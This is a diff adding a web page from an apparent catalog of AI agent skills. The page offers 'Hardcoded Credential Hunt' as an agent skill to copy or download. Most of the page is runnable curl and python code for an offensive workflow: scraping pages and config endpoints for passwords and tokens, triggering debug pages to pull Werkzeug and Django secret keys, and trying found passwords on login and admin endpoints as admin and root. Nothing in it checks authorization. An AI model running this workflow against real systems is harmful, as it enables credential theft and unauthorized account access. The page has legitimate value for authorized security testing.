@@ -1,0 +1,138 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Detect hardcoded passwords in HTML forms, JavaScript, and API responses.">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>Hardcoded Credential Hunt · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>Hardcoded Credential Hunt</h1>
+<p class="lede">Detect hardcoded passwords in HTML forms, JavaScript, and API responses.</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-hardcoded-credential-hunt-7d96e6177b/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-hardcoded-credential-hunt-7d96e6177b-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/recon/hardcoded-credential-hunt/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/recon/hardcoded-credential-hunt/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><p>Detect credentials baked into client-side code or HTML responses. Targets include master passwords in form <code>value</code> attributes, secret keys in inline scripts, API tokens in configuration endpoints, and plaintext credentials leaked through debug error pages. This class of vulnerability bypasses authentication entirely — no brute force required.</p><h4>When to Use</h4><ul><li>An application serves HTML forms with pre-filled or hidden password fields.</li><li>A configuration endpoint (<code>/api/config</code>, <code>/env</code>, <code>/settings</code>) returns JSON with credential-like strings.</li><li>A debug/error page leaks application secrets in JavaScript variables.</li><li>An unauthenticated API endpoint returns data that controls authentication (reset, exit registration, admin actions).</li><li>JavaScript bundles contain string assignments matching password patterns.</li></ul><h4>Prerequisites</h4><ul><li><code>terminal</code> with curl and python3.</li><li>A target serving HTML, JSON, or JavaScript without proper authentication on configuration/settings endpoints.</li><li>Access to at least one public page, form, or API endpoint.</li></ul><h4>How to Run</h4><pre><code class="language-bash"># Scan HTML for password fields with pre-filled values
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.com/PATH&quot; | grep -Poi &#x27;(?:password|passwd|senha|pass|pwd|secret)\s*[=:&quot;]\s*&quot;?[^&quot;&amp;\s]{4,30}&quot;?&#x27; | head -10
+
+# Scan JSON config endpoints for credential-like keys
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.com/api/config&quot; | python3 -c &quot;
+import sys, json, re
+try:
+    data = json.load(sys.stdin)
+    for k, v in data.items() if isinstance(data, dict) else []:
+        if any(x in k.lower() for x in [&#x27;pass&#x27;,&#x27;secret&#x27;,&#x27;key&#x27;,&#x27;token&#x27;,&#x27;auth&#x27;]):
+            print(f&#x27;{k}: {v}&#x27;)
+except: pass
+&quot;
+</code></pre><h4>Quick Detection</h4><pre><code class="language-bash"># Scan HTML for password fields with pre-filled values
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.com/PATH&quot; | grep -Poi &#x27;(?:password|passwd|senha|pass|pwd|secret)\s*[=:&quot;]\s*&quot;?[^&quot;&amp;\s]{4,30}&quot;?&#x27; | head -10
+
+# Scan JSON config endpoints for credential-like keys
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.com/api/config&quot; | python3 -c &quot;
+import sys, json, re
+try:
+    data = json.load(sys.stdin)
+    for k, v in data.items() if isinstance(data, dict) else []:
+        if any(x in k.lower() for x in [&#x27;pass&#x27;,&#x27;secret&#x27;,&#x27;key&#x27;,&#x27;token&#x27;,&#x27;auth&#x27;]):
+            print(f&#x27;{k}: {v}&#x27;)
+except: pass
+&quot;
+
+# Scan inline JavaScript for hardcoded secrets
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.com/&quot; | grep -Po &#x27;(?:SECRET|PASSWORD|API_KEY|TOKEN)\s*=\s*&quot;[^&quot;]{8,}&quot;&#x27; | head -10</code></pre><h4>Procedure</h4><h5>Phase 1 — HTML Form Inspection</h5><p>Look for password fields with <code>value</code> attributes or hidden inputs containing credentials:</p><pre><code class="language-bash"># Extract all password inputs
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.com/PATH&quot; | python3 -c &quot;
+import sys, re
+html = sys.stdin.read()
+# Inputs with type=password and non-empty value
+for m in re.finditer(r&#x27;&lt;input[^&gt;]*type\s*=\s*[\&quot;\&#x27;]password[\&quot;\&#x27;][^&gt;]*value\s*=\s*[\&quot;\&#x27;]([^\&quot;\&#x27;]+)[\&quot;\&#x27;]&#x27;, html):
+    print(f&#x27;PASSWORD FIELD: {m.group(1)}&#x27;)
+# Hidden inputs that look like passwords
+for m in re.finditer(r&#x27;&lt;input[^&gt;]*type\s*=\s*[\&quot;\&#x27;]hidden[\&quot;\&#x27;][^&gt;]*name\s*=\s*[\&quot;\&#x27;]([^\&quot;\&#x27;]*(?:pass|senha|secret|token|key)[^\&quot;\&#x27;]*)[\&quot;\&#x27;][^&gt;]*value\s*=\s*[\&quot;\&#x27;]([^\&quot;\&#x27;]+)[\&quot;\&#x27;]&#x27;, html, re.IGNORECASE):
+    print(f&#x27;HIDDEN CREDENTIAL: {m.group(1)} = {m.group(2)}&#x27;)
+&quot;</code></pre><h5>Phase 2 — Configuration Endpoint Probing</h5><p>Probe common config endpoints that may leak credentials:</p><pre><code class="language-bash">for path in /api/config /api/settings /env /api/env /config.json /api/config.json \
+            /api/v1/config /api/configuration /api/v2/settings /api/status; do
+  result=$(curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.com$path&quot; -w &quot;\n%{http_code}&quot; 2&gt;/dev/null)
+  code=$(echo &quot;$result&quot; | tail -1)
+  if [ &quot;$code&quot; = &quot;200&quot; ]; then
+    echo &quot;=== $path (200) ===&quot;
+    echo &quot;$result&quot; | python3 -c &quot;
+import sys, json, re
+data = sys.stdin.read()
+# Try JSON
+try:
+    obj = json.loads(data)
+    for k, v in obj.items() if isinstance(obj, dict) else []:
+        if any(x in str(k).lower() for x in [&#x27;pass&#x27;,&#x27;secret&#x27;,&#x27;key&#x27;,&#x27;token&#x27;,&#x27;auth&#x27;,&#x27;jwt&#x27;]):
+            print(f&#x27;  {k}: {v}&#x27;)
+except:
+    # Try regex on plain text
+    for m in re.finditer(r&#x27;(?:password|passwd|secret|token|api[_-]?key)\s*[=:]\s*[\&quot;&#x27;]([^\&quot;&#x27;]{4,})[\&quot;&#x27;]&#x27;, data, re.I):
+        print(f&#x27;  {m.group(0)}&#x27;)
+&quot; | head -20
+  fi
+done</code></pre><h5>Phase 3 — Debug Error Page Analysis</h5><p>Werkzeug, Django, and Express debug pages often leak secrets in inline JavaScript:</p><pre><code class="language-bash"># Trigger an error and check for credential leaks
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.com:5000/ERROR_TRIGGER_PATH&quot; -o /tmp/error.html
+python3 - &lt;&lt;&#x27;PY&#x27;
+import re
+html = open(&#x27;/tmp/error.html&#x27;).read()
+# Werkzeug debugger SECRET
+match = re.search(r&#x27;SECRET\s*=\s*[&quot;]([^&quot;\&#x27;]+)[&quot;]&#x27;, html)
+if match: print(f&#x27;WERKZEUG_SECRET: {match.group(1)}&#x27;)
+# Django settings
+for m in re.finditer(r&#x27;SECRET_KEY\s*=\s*[&quot;]([^&quot;\&#x27;]+)[&quot;]&#x27;, html):
+    print(f&#x27;DJANGO_SECRET: {m.group(1)}&#x27;)
+# Generic credential patterns
+for m in re.finditer(r&#x27;(?:PASSWORD|PASS|TOKEN|API_KEY)\s*=\s*[&quot;]([^&quot;\&#x27;]{6,})[&quot;]&#x27;, html, re.I):
+    print(f&#x27;LEAKED: {m.group(0)}&#x27;)
+PY</code></pre><h5>Phase 4 — Authentication Bypass Testing</h5><p>When a hardcoded password is found, test it against all authentication endpoints:</p><pre><code class="language-bash">PASSWORD=&quot;found_password&quot;
+# Test against common auth endpoints
+for endpoint in /login /api/login /api/auth/login /auth /admin /api/admin; do
+  for user in admin administrator root; do
+    code=$(curl --max-time 30 --connect-timeout 10 -sk -o /dev/null -w &quot;%{http_code}&quot; \
+      -d &quot;username=$user&amp;password=$PASSWORD&quot; \
+      &quot;https://target.com$endpoint&quot;)
+    if [ &quot;$code&quot; = &quot;302&quot; ] || [ &quot;$code&quot; = &quot;200&quot; ]; then
+      echo &quot;SUCCESS: $user:$PASSWORD at $endpoint (HTTP $code)&quot;
+    fi
+  done
+done</code></pre><h4>Pitfalls</h4><ul><li><strong>Placeholder values look real.</strong> Test <code>password123</code>, <code>changeme</code>, and empty strings before reporting — they are often development defaults.</li><li><strong>The credential may be scoped.</strong> A password for &quot;exit registration&quot; is not a full admin password. Map the credential to its actual permissions before scoring.</li><li><strong>Form values may be dynamic.</strong> Check if the password changes per session (CSRF token pattern) vs. being truly static.</li><li><strong>Base64 is not encryption.</strong> Decode any base64-looking strings found in JavaScript — they frequently contain credentials.</li><li><strong>Rate limiting may block testing.</strong> Space authentication attempts 2-3 seconds apart.</li></ul><h4>Verification</h4><ol><li><strong>Confirm the credential is static:</strong> fetch the page/endpoint three times and verify the password value is identical each time.</li><li><strong>Confirm it grants access:</strong> use the credential at the intended endpoint and compare against a known-failed attempt with a random wrong credential. A bare 200/302 is not proof — catch-all apps return 200 on failure. Require a body diff: session token issued, redirect to an authenticated area, or account-specific content absent from the failed attempt.</li><li><strong>Map the privilege level:</strong> test the credential against other endpoints to determine scope (read-only, write, admin, reset).</li><li><strong>Check for audit trail:</strong> repeat the access with a unique identifier in the request to verify the action appears in logs (confirms real impact).</li></ol><hr><h4>Related Skills</h4><ul><li><strong><code>api-noauth-hunt</code></strong> — Exploiting API endpoints that lack authentication entirely.</li><li><strong><code>js-secrets-extraction</code></strong> — Finding API keys and tokens in JavaScript bundles.</li><li><strong><code>source-leak-hunt</code></strong> — Detecting exposed configuration files (.env, wp-config, etc.).</li><li><strong><code>flask-werkzeug-attack</code></strong> — Exploiting Werkzeug debugger SECRET leaks and traceback disclosure.</li></ul></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/recon/hardcoded-credential-hunt">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>hardcoded-credential-hunt</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 3c65a5ab38380d2a8cf7e021bd792d4bc3bf7c88583b55ca10d2767e5cd49bf7</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
